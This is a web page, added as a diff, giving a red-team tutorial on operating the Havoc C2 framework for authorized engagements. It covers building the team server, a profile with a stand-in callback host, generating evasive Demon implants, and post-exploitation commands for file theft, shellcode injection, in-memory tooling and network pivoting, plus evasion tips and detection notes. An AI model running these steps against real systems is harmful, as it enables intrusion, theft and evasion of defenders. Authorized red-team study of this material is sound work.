@@ -1,0 +1,329 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Operating Havoc C2 | risks.dev</title>
+<meta name="description" content="Deploy a Havoc C2 team server with Yaotl malleable profiles, generate evasive Demon agents using indirect syscalls and sleep obfuscation, and run...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/operating-havoc-c2">
+<meta property="og:title" content="Operating Havoc C2 | risks.dev">
+<meta property="og:description" content="Deploy a Havoc C2 team server with Yaotl malleable profiles, generate evasive Demon agents using indirect syscalls and sleep obfuscation, and run...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/operating-havoc-c2">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Operating Havoc C2</h1>
+<p class="lead">Deploy a Havoc C2 team server with Yaotl malleable profiles, generate evasive Demon agents using indirect syscalls and sleep obfuscation, and run post-exploitation and pivoting operations. Use during authorized, rules-of-engagement-bound red-team engagements for adversary emulation requiring a full C2 lifecycle (server setup, evasive implant generation, tasking, and lateral pivoting).</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-opsec-and-detection-considerations">OPSEC and Detection Considerations</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing, sanctioned red-team engagements, and education only. Deploying a C2 framework or its agents against systems you do not own or lack explicit written authorization to test is illegal. Operate strictly within a signed rules-of-engagement document.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Havoc is an open-source, modern command-and-control framework created by <code>@C5pider</code> (<a href="https://github.com/HavocFramework/Havoc" rel="nofollow noopener">https://github.com/HavocFramework/Havoc</a>). Its primary implant, the <strong>Demon</strong>, is written in C and assembly and was designed from the ground up for evasion: it supports indirect syscalls (Hell&#39;s Gate / Halo&#39;s Gate), return-address and stack spoofing, and sleep obfuscation techniques (Ekko / FOLIAGE) that encrypt the agent in memory while it sleeps. The <strong>team server</strong> is the backend that starts listeners, queues tasks, manages agent check-ins, and brokers operator connections over an encrypted WebSocket. Operators connect with the Havoc <strong>client</strong>, a Qt GUI.</p>
+<p>Havoc&#39;s behavior is driven by a <strong>Yaotl profile</strong> — a configuration language forked from HashiCorp&#39;s HCL — which defines the team server, operators, listeners, and Demon defaults. Because Havoc has been observed in real intrusions and is favored for its evasion features, exercising it during authorized engagements is valuable for emulating advanced adversary tradecraft and for testing whether EDR and network sensors detect its HTTP(S) C2 and in-memory techniques. This skill covers building Havoc, writing a profile, launching the team server, generating Demon agents, and running post-exploitation and lateral movement.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When an authorized red-team engagement calls for an evasive, GUI-driven C2</li>
+<li>When emulating an adversary that uses Havoc/Demon (per threat intelligence) in a purple-team exercise</li>
+<li>When validating EDR detection of indirect syscalls, sleep obfuscation, and stack spoofing</li>
+<li>When demonstrating post-exploitation impact and lateral movement for a report</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>A dedicated Linux host (Debian/Ubuntu/Kali) for the team server</li>
+<li>Go 1.18+ for the team server; Python 3.10 and Qt5 libraries for the client</li>
+<li>mingw-w64 and nasm for cross-compiling the Demon for Windows targets</li>
+<li>Signed authorization / rules of engagement</li>
+</ul>
+<p>Install dependencies and build from source:</p>
+<pre tabindex="0"><code># Clone the framework
+git clone https://github.com/HavocFramework/Havoc.git
+cd Havoc
+
+# Debian/Ubuntu/Kali build dependencies
+sudo apt update &amp;&amp; sudo apt install -y \
+  git build-essential cmake libfontconfig1 libglu1-mesa-dev libgtest-dev \
+  libspdlog-dev libboost-all-dev libncurses5-dev libgdbm-dev libssl-dev \
+  libreadline-dev libffi-dev libsqlite3-dev libbz2-dev qtbase5-dev qtchooser \
+  qt5-qmake qtbase5-dev-tools libqt5websockets5 libqt5websockets5-dev \
+  qtdeclarative5-dev golang-go python3.10 python3.10-dev mingw-w64 nasm
+
+# Build the team server
+make ts-build
+
+# Build the client
+make client-build</code></pre>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Author a Yaotl profile defining team server, operators, and a listener</li>
+<li>Launch the Havoc team server and connect with the client</li>
+<li>Create an HTTP(S) listener</li>
+<li>Generate an evasive Demon agent (EXE / shellcode) with sleep obfuscation</li>
+<li>Interact with the Demon and run post-exploitation commands</li>
+<li>Execute .NET assemblies and BOFs in-memory</li>
+<li>Pivot through the beachhead via SOCKS and port forwarding</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+<th>Use in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>The Demon&#39;s HTTP(S) listener carries C2 over web protocols to blend with normal traffic</td>
+</tr>
+</tbody></table></div>
+<p>Related techniques exercised by the workflow:</p>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1027.007</td>
+<td>Obfuscated Files or Information: Dynamic API Resolution (indirect syscalls)</td>
+</tr>
+<tr>
+<td>T1620</td>
+<td>Reflective Code Loading (in-memory .NET / BOF)</td>
+</tr>
+<tr>
+<td>T1055</td>
+<td>Process Injection</td>
+</tr>
+<tr>
+<td>T1090.001</td>
+<td>Internal Proxy (SOCKS pivot)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-write-a-yaotl-profile">Step 1: Write a Yaotl profile</h3>
+<p>Create <code>profiles/engagement.yaotl</code> defining the team server, an operator, and an HTTP listener. Yaotl is HCL-style:</p>
+<pre tabindex="0"><code>Teamserver {
+    Host = &quot;0.0.0.0&quot;
+    Port = 40056
+
+    Build {
+        Compiler64 = &quot;/usr/bin/x86_64-w64-mingw32-gcc&quot;
+        Nasm = &quot;/usr/bin/nasm&quot;
+    }
+}
+
+Operators {
+    user &quot;operator1&quot; {
+        Password = &quot;ChangeMe_Str0ng!&quot;
+    }
+}
+
+Listeners {
+    Http {
+        Name     = &quot;https-listener&quot;
+        Hosts    = [&quot;c2.example.com&quot;]
+        HostBind = &quot;0.0.0.0&quot;
+        PortBind = 443
+        PortConn = 443
+        Secure   = true   # HTTPS
+    }
+}
+
+Demon {
+    Sleep = 30
+    Jitter = 25
+
+    TrustXForwardedFor = false
+
+    Injection {
+        Spawn64 = &quot;C:\\Windows\\System32\\notepad.exe&quot;
+        Spawn32 = &quot;C:\\Windows\\SysWOW64\\notepad.exe&quot;
+    }
+}</code></pre>
+<h3 id="s-step-2-launch-the-team-server">Step 2: Launch the team server</h3>
+<p>Run the team server with your profile (privileged ports may require sudo):</p>
+<pre tabindex="0"><code># Verbose run with a custom profile
+./havoc server --profile profiles/engagement.yaotl -v
+
+# Add debug logging
+./havoc server --profile profiles/engagement.yaotl --verbose --debug</code></pre>
+<h3 id="s-step-3-connect-with-the-client">Step 3: Connect with the client</h3>
+<p>Launch the Qt client and connect to the team server using the operator credentials from the profile:</p>
+<pre tabindex="0"><code>./havoc client</code></pre>
+<p>In the connect dialog: enter the team server host, port <code>40056</code>, operator name <code>operator1</code>, and the profile password. The Demon panel and listener views appear once connected.</p>
+<h3 id="s-step-4-create-verify-a-listener">Step 4: Create / verify a listener</h3>
+<p>The HTTP listener defined in the profile loads automatically. To add another at runtime use <strong>Listeners → Add</strong> in the GUI and configure: Name, Hosts (callback domains/IPs), HostBind, PortBind, PortConn, and whether it is Secure (HTTPS).</p>
+<h3 id="s-step-5-generate-a-demon-agent">Step 5: Generate a Demon agent</h3>
+<p>In the GUI go to <strong>Attack → Payload</strong> and configure the Demon build:</p>
+<ul>
+<li><strong>Listener:</strong> <code>https-listener</code></li>
+<li><strong>Architecture:</strong> <code>x64</code></li>
+<li><strong>Format:</strong> <code>Windows Exe</code>, <code>Windows Dll</code>, or <code>Windows Shellcode</code></li>
+<li><strong>Sleep:</strong> e.g., <code>30</code> seconds with jitter</li>
+<li><strong>Indirect Syscalls:</strong> Enabled (Hell&#39;s Gate / Halo&#39;s Gate)</li>
+<li><strong>Sleep Technique:</strong> <code>Ekko</code> (encrypts agent memory during sleep)</li>
+<li><strong>Stack Spoofing / Proxy Loading:</strong> Enabled</li>
+<li><strong>Sleep Jmp Gadget:</strong> as available</li>
+</ul>
+<p>Click <strong>Generate</strong> to produce the payload. Deliver it to the target through your authorized initial-access method.</p>
+<h3 id="s-step-6-interact-with-the-demon">Step 6: Interact with the Demon</h3>
+<p>When a Demon checks in it appears in the session table. Right-click → <strong>Interact</strong> (or double-click) to open the console. Core post-exploitation commands:</p>
+<pre tabindex="0"><code># Situational awareness
+whoami
+pwd
+ls
+ps
+ipconfig
+net localgroup administrators
+
+# Token / privilege
+getprivs
+token list
+
+# File operations
+download C:\Users\victim\Documents\secrets.docx
+upload /opt/tools/tool.exe C:\Windows\Temp\tool.exe</code></pre>
+<h3 id="s-step-7-in-memory-execution-net-and-bofs">Step 7: In-memory execution (.NET and BOFs)</h3>
+<p>The Demon supports in-memory execution of .NET assemblies and Beacon Object Files, avoiding disk writes:</p>
+<pre tabindex="0"><code># Execute a .NET assembly in-memory (e.g., Seatbelt, Rubeus)
+dotnet inline-execute /opt/tools/Seatbelt.exe -group=system
+
+# Run a Beacon Object File
+inline-execute /opt/bofs/whoami.o</code></pre>
+<h3 id="s-step-8-process-injection-and-migration">Step 8: Process injection and migration</h3>
+<pre tabindex="0"><code># Inject shellcode into a spawned/target process
+shellcode inject x64 PID /tmp/payload.bin
+
+# Run an assembly under a sacrificial process per profile Injection settings
+proc create C:\Windows\System32\notepad.exe</code></pre>
+<h3 id="s-step-9-pivot-into-segmented-networks">Step 9: Pivot into segmented networks</h3>
+<pre tabindex="0"><code># Start a SOCKS5 proxy through the Demon for proxychains tooling
+socks add 1080
+
+# Port forward (reverse) to reach an internal service
+rportfwd add 8443 10.0.5.20 443</code></pre>
+<h3 id="s-step-10-clean-up">Step 10: Clean up</h3>
+<pre tabindex="0"><code># Remove uploaded artifacts and exit the agent cleanly
+rm C:\Windows\Temp\tool.exe
+exit</code></pre>
+<p>Stop the team server (<code>Ctrl-C</code>) and revoke operator credentials at engagement end.</p>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Resource</th>
+<th>Purpose</th>
+<th>Link</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Havoc Framework</td>
+<td>Source and releases</td>
+<td><a href="https://github.com/HavocFramework/Havoc" rel="nofollow noopener">https://github.com/HavocFramework/Havoc</a></td>
+</tr>
+<tr>
+<td>Havoc Documentation</td>
+<td>Official docs (teamserver, profiles, agent)</td>
+<td><a href="https://havocframework.com/docs" rel="nofollow noopener">https://havocframework.com/docs</a></td>
+</tr>
+<tr>
+<td>Havoc Profiles</td>
+<td>Sample Yaotl profiles</td>
+<td><a href="https://github.com/HavocFramework/Havoc/tree/main/profiles" rel="nofollow noopener">https://github.com/HavocFramework/Havoc/tree/main/profiles</a></td>
+</tr>
+<tr>
+<td>MITRE ATT&amp;CK T1071.001</td>
+<td>Web Protocols</td>
+<td><a href="https://attack.mitre.org/techniques/T1071/001/" rel="nofollow noopener">https://attack.mitre.org/techniques/T1071/001/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-opsec-and-detection-considerations">OPSEC and Detection Considerations</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Demon feature</th>
+<th>Purpose</th>
+<th>Defender detection opportunity</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Indirect syscalls (Hell&#39;s/Halo&#39;s Gate)</td>
+<td>Bypass user-mode API hooks</td>
+<td>Kernel ETW (Threat-Intelligence provider), call-stack anomalies</td>
+</tr>
+<tr>
+<td>Sleep obfuscation (Ekko)</td>
+<td>Encrypt agent in memory while sleeping</td>
+<td>Memory scanning between sleeps, timer-queue/ROP artifacts</td>
+</tr>
+<tr>
+<td>Stack spoofing</td>
+<td>Hide implant in call stacks</td>
+<td>Unbacked-memory thread start, spoofed-frame heuristics</td>
+</tr>
+<tr>
+<td>HTTP(S) C2</td>
+<td>Blend with web traffic</td>
+<td>Beaconing periodicity, JA3/TLS fingerprint, malleable headers</td>
+</tr>
+</tbody></table></div>
+<ul>
+<li>Tune <code>Sleep</code> and <code>Jitter</code> high to reduce beacon regularity.</li>
+<li>Front HTTP(S) listeners with nginx/Apache redirectors; never expose the team server IP.</li>
+<li>Prefer in-memory <code>dotnet inline-execute</code> / BOFs over spawning child processes.</li>
+</ul>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Havoc team server and client built from source successfully</li>
+<li><input disabled="" type="checkbox"> Yaotl profile authored with team server, operator, and HTTP(S) listener</li>
+<li><input disabled="" type="checkbox"> Team server launched with the profile and operator connected via client</li>
+<li><input disabled="" type="checkbox"> HTTP(S) listener active</li>
+<li><input disabled="" type="checkbox"> Evasive Demon agent generated with sleep obfuscation and indirect syscalls</li>
+<li><input disabled="" type="checkbox"> Demon checks in and post-exploitation commands run</li>
+<li><input disabled="" type="checkbox"> A .NET assembly or BOF executed in-memory</li>
+<li><input disabled="" type="checkbox"> SOCKS proxy or port-forward established for pivoting</li>
+<li><input disabled="" type="checkbox"> Artifacts removed, agent exited, and team server stopped at cleanup</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>operating-havoc-c2</code></li>
+<li>MITRE ATT&amp;CK: T1071.001</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-havoc-framework">Havoc Framework</a>, <a href="/wiki/security-tools#t-havoc-documentation">Havoc Documentation</a>, <a href="/wiki/security-tools#t-havoc-profiles">Havoc Profiles</a>, <a href="/wiki/security-tools#t-mitre-att-ck-t1071-001">MITRE ATT&amp;CK T1071.001</a></li>
+<li><a href="/skills/operating-havoc-c2/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/building-red-team-c2-infrastructure-with-havoc">Building Red Team C2 Infrastructure with Havoc</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/operating-sliver-c2">Operating Sliver C2</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-c2-infrastructure-with-sliver-framework">Building C2 Infrastructure with Sliver Framework</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/analyzing-command-and-control-communication">Analyzing Command-and-Control Communication</a></li><li><a href="/wiki/guides/conducting-full-scope-red-team-engagement">Conducting Full-Scope Red Team Engagement</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
